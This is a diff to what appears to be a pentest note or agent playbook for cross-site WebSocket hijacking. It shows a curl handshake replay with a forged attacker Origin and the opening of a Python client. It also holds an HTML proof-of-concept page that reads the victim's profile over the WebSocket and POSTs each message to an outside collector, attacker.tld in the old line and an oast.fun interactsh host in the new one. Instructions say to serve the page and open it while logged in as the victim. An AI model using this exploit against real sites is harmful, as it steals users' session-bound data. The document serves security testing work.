@@ -27,8 +27,8 @@ records the handshake). Replay with a client in the sandbox:
 curl -si --http1.1 -H 'Connection: Upgrade' -H 'Upgrade: websocket' \
   -H 'Sec-WebSocket-Version: 13' -H 'Sec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==' \
   -H 'Cookie: session=A_SESSION' -H 'Origin: https://attacker.tld' https://target.com/ws | head -5
-# full client (pip install websockets if it is missing)
-python - <<'E'
+# full client (`websockets` is installed)
+python3 - <<'E'
 import asyncio, websockets, json
 async def m():
     async with websockets.connect("wss://target.com/ws",
@@ -58,9 +58,14 @@ E
 <script>
 const ws = new WebSocket("wss://target.com/ws");
 ws.onopen = () => ws.send(JSON.stringify({type:"get_profile"}));
-ws.onmessage = e => fetch("https://attacker.tld/c", {method:"POST", body:e.data});
+ws.onmessage = e => { document.body.innerText += e.data + "\n";
+  fetch("https://cswsh.<id>.oast.fun/c", {method:"POST", body:e.data}); };
 </script>
 ```
+
+Serve it from `/workspace/pocs/` (`python3 -m http.server 8088 -d /workspace/pocs`)
+and open `http://127.0.0.1:8088/cswsh.html` in the browser tool while logged in
+as the victim account; the page and the interactsh log both show the data.
 
 Works only when the session cookie is sent cross-site: `SameSite=None`, or the
 attacker page is same-site (a subdomain). Check `Set-Cookie` before claiming.
